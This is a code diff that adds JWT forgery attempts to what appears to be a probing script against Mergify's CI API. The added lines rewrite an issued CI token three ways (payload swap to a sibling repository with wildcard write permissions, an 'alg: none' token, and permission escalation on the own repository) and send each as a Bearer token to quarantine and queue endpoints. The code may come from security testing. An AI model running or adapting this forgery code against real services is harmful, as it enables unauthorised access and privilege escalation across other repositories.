@@ -40,6 +40,24 @@ const paths = [
   `/ci/${own}/oidc/exchanges`,
   `/orgs/${own}/role-grants/me`,
 ];
+// CI-token forgery: Mergify signs this JWT itself; retarget it to a sibling repo of the SAME owner (ar-bpvp).
+const [h64, p64, s64] = exBody.token.split(".");
+const hdr = JSON.parse(Buffer.from(h64, "base64url"));
+console.log("CI TOKEN HEADER", JSON.stringify(hdr));
+const b = (o) => Buffer.from(JSON.stringify(o)).toString("base64url");
+const swapped = { ...ci, repository_id: Number(process.env.OTHER_REPO_ID || 1440884463), permissions: { "*": "write" } };
+const forged = {
+  "payload-swap-keep-sig": `${h64}.${b(swapped)}.${s64}`,
+  "alg-none": `${b({ ...hdr, alg: "none" })}.${b(swapped)}.`,
+  "perm-escalate-own-repo-keep-sig": `${h64}.${b({ ...ci, permissions: { ci_reporting: "write", quarantines: "write", merge_queue: "read" } })}.${s64}`,
+};
+for (const [n, t] of Object.entries(forged)) {
+  mask(t);
+  const target = n.startsWith("perm") ? `/repos/${own}/${repo}/queues` : `/ci/${own}/repositories/${process.env.OTHER_REPO || "ar-bpvp"}/quarantines`;
+  const res = await fetch(API + target, { headers: { authorization: `Bearer ${t}` } });
+  console.log("CALL", res.status, `FORGED:${n}`, target, (await res.text()).slice(0, 200).replace(/\s+/g, " "));
+  await sleep(500);
+}
 for (const p of paths) {
   const res = await fetch(API + p, { headers: { authorization: `Bearer ${exBody.token}` } });
   console.log("CALL", res.status, p, (await res.text()).slice(0, 220).replace(/\s+/g, " "));
